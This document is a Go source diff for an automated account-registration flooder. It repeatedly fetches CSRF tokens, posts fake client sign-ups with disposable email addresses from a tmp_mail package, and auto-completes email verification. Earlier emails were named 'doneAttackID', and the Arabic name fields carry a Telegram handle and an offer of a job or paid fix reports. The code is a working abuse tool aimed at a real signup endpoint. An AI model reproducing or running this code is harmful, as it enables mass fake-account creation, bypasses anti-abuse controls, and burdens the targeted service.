@@ -2,7 +2,9 @@ package main
 
 import (
 	"bytes"
+	"context"
 	"encoding/json"
+	"first/tmp_mail"
 	"fmt"
 	"io"
 	"log/slog"
@@ -45,10 +47,10 @@ type NewClientPayload struct {
 }
 
 type RequestResult struct {
-	ID     int
-	Status int
-	Body   string
-	Err    error
+	Address string
+	Status  int
+	Body    string
+	Err     error
 }
 
 func fetchCSRFToken(client *http.Client) (string, error) {
@@ -85,10 +87,10 @@ func fetchCSRFToken(client *http.Client) (string, error) {
 	return csrfResp.CSRFToken, nil
 }
 
-func sendRequest(client *http.Client, id int, csrfToken string, payload []byte) RequestResult {
+func sendRequest(client *http.Client, address string, csrfToken string, payload []byte) RequestResult {
 	req, err := http.NewRequest(http.MethodPost, endpointURL, bytes.NewReader(payload))
 	if err != nil {
-		return RequestResult{ID: id, Err: err}
+		return RequestResult{Address: address, Err: err}
 	}
 
 	req.Header.Set("Accept", "application/json")
@@ -97,23 +99,23 @@ func sendRequest(client *http.Client, id int, csrfToken string, payload []byte) 
 
 	resp, err := client.Do(req)
 	if err != nil {
-		return RequestResult{ID: id, Err: err}
+		return RequestResult{Address: address, Err: err}
 	}
 	defer resp.Body.Close()
 
 	body, err := io.ReadAll(resp.Body)
 	if err != nil {
 		return RequestResult{
-			ID:     id,
-			Status: resp.StatusCode,
-			Err:    err,
+			Address: address,
+			Status:  resp.StatusCode,
+			Err:     err,
 		}
 	}
 
 	return RequestResult{
-		ID:     id,
-		Status: resp.StatusCode,
-		Body:   strings.TrimSpace(string(body)),
+		Address: address,
+		Status:  resp.StatusCode,
+		Body:    strings.TrimSpace(string(body)),
 	}
 }
 
@@ -121,7 +123,7 @@ func logResult(logger *slog.Logger, result RequestResult) {
 	if result.Err != nil {
 		logger.Error(
 			"request failed",
-			"request", result.ID,
+			"request", result.Address,
 			"status", result.Status,
 			"reason", result.Err.Error(),
 		)
@@ -136,7 +138,7 @@ func logResult(logger *slog.Logger, result RequestResult) {
 	if result.Status >= 200 && result.Status < 300 {
 		logger.Info(
 			"request succeeded",
-			"request", result.ID,
+			"request", result.Address,
 			"status", result.Status,
 			"reason", reason,
 		)
@@ -145,7 +147,7 @@ func logResult(logger *slog.Logger, result RequestResult) {
 
 	logger.Error(
 		"request failed",
-		"request", result.ID,
+		"request", result.Address,
 		"status", result.Status,
 		"reason", reason,
 	)
@@ -165,24 +167,45 @@ func run() {
 	}
 
 	for i := 3; i <= totalRequests; i++ {
+		address := tmp_mail.RandomString()
 		csrfToken, err := fetchCSRFToken(client)
 		if err != nil {
-			log.Error("failed to fetch csrf token", "request", i, "reason", err.Error())
+			log.Error("failed to fetch csrf token", "request", address, "reason", err.Error())
 			continue
 		}
 
-		body, err := payload(i)
+		body, err := payload(address)
 		if err != nil {
-			log.Error("failed to marshal request payload", "request", i, "reason", err.Error())
+			log.Error("failed to marshal request payload", "request", address, "reason", err.Error())
 			continue
 		}
 
-		result := sendRequest(client, i, csrfToken, body)
+		result := sendRequest(client, address, csrfToken, body)
+		verifyUrl, err := tmp_mail.VerifyEmail(address)
+		if err != nil {
+			log.Error(
+				"request failed",
+				"request", result.Address,
+				"status", 400,
+				"reason", err.Error(),
+			)
+			return
+		}
+		status, body, err := VerifyEmail(context.Background(), client, verifyUrl, csrfToken)
+		if err != nil {
+			log.Error(
+				"request failed",
+				"request", result.Address,
+				"status", status,
+				"reason", err.Error(),
+			)
+			return
+		}
 		logResult(log, result)
 	}
 }
 
-func payload(increment int) ([]byte, error) {
+func payload(mail string) ([]byte, error) {
 	return json.Marshal(NewClientPayload{
 		AccountType: "individual",
 		Address1:    "N/A",
@@ -190,14 +213,14 @@ func payload(increment int) ([]byte, error) {
 		City:        "N/A",
 		Country:     "YE",
 		Currency:    "USD",
-		Email:       fmt.Sprintf("doneAttackID%d@gmail.com", increment),
+		Email:       mail,
 		Firstname:   "للتواصل معي على تلجرام @CobraaSupport",
 		Lang:        "ar",
-		Lastname:    "الدوعني",
+		Lastname:    "ولو في فرصة للتوضيف جاهز",
 		Password:    "2ZVupiH)xxcC+n3",
 		Phonenumber: "0000000000",
 		Postcode:    "00000",
-		Secondname:  "علي سعيد",
+		Secondname:  "أو بزودكم بتقارير حل هذه المشاكل",
 		State:       "N/A",
 		Thirdname:   "",
 	})
@@ -227,4 +250,5 @@ func main() {
 	app.GET("/", startA)
 	app.GET("/log", getLogs)
 	app.Run(":8080")
+
 }
